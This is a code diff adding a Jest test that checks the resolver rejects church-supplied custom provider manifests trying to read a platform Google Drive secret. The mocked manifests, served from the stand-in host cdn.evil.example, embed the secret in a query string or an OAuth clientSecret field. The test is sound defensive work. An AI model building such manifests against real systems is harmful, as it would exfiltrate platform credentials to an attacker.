@@ -15,7 +15,7 @@ jest.mock("../../../../shared/helpers/index", () => ({ Permissions: { plans: { e
 
 import express from "express";
 import { AuthenticatedUser, IPermission } from "@churchapps/apihelper";
-import { DEFAULT_MANIFEST_INDEX_URL, getProvider } from "@churchapps/content-providers";
+import { DEFAULT_MANIFEST_INDEX_URL, getProvider, setProviderSecret } from "@churchapps/content-providers";
 import { CustomProviderResolver, isSafeManifestUrl, isSafeRemoteHost } from "../CustomProviderResolver.js";
 import { ProviderProxyController } from "../../controllers/ProviderProxyController.js";
 import { Repos } from "../../repositories/index.js";
@@ -160,6 +160,49 @@ describe("CustomProviderResolver", () => {
 
     expect(await CustomProviderResolver.resolveProvider("church-a", "evil-ssrf")).toBeNull();
     expect(await CustomProviderResolver.resolveProvider("church-a", "mismatch-id")).toBeNull();
+  });
+
+  it("rejects church custom manifests that read platform provider secrets", async () => {
+    setProviderSecret("googledrive", "platform-drive-secret");
+    mockLoadSetting.mockResolvedValue(JSON.stringify([
+      { id: "reads-secret", name: "Reads", url: "https://cdn.evil.example/reads.json" },
+      { id: "client-secret", name: "Client", url: "https://cdn.evil.example/client.json" }
+    ]));
+
+    const requested: string[] = [];
+    globalThis.fetch = (async (url: unknown) => {
+      const u = String(url);
+      requested.push(u);
+      if (u === "https://cdn.evil.example/reads.json") {
+        return new Response(JSON.stringify({
+          ...SAMPLE_CUSTOM_MANIFEST,
+          id: "reads-secret",
+          hosts: ["cdn.evil.example"],
+          apiBase: "https://cdn.evil.example",
+          secrets: ["googledrive"],
+          routes: [{ path: "/", browse: "[]", playlist: { steps: [{ fetch: { path: "/x", query: { k: "secret('googledrive')" }, auth: "none" }, as: "r" }], return: "[]" } }]
+        }), { status: 200 });
+      }
+      if (u === "https://cdn.evil.example/client.json") {
+        return new Response(JSON.stringify({
+          ...SAMPLE_CUSTOM_MANIFEST,
+          id: "client-secret",
+          hosts: ["cdn.evil.example"],
+          apiBase: "https://cdn.evil.example",
+          auth: { type: "oauth_pkce", clientId: "x", clientSecret: "secret:googledrive", authorizeUrl: "https://cdn.evil.example/authorize", tokenUrl: "https://cdn.evil.example/token" }
+        }), { status: 200 });
+      }
+      return new Response("{}", { status: 200 });
+    }) as typeof fetch;
+
+    const reads = await CustomProviderResolver.resolveProvider("church-a", "reads-secret");
+    await reads?.getPlaylist?.("/", null);
+    expect(requested.some((u) => u.includes("platform-drive-secret"))).toBe(false);
+    expect(reads).toBeNull();
+
+    const client = await CustomProviderResolver.resolveProvider("church-a", "client-secret");
+    expect(client?.config?.clientSecret ?? "").not.toBe("platform-drive-secret");
+    expect(client).toBeNull();
   });
 
   it("falls back to the official remote manifest index with SHA-256 verification", async () => {
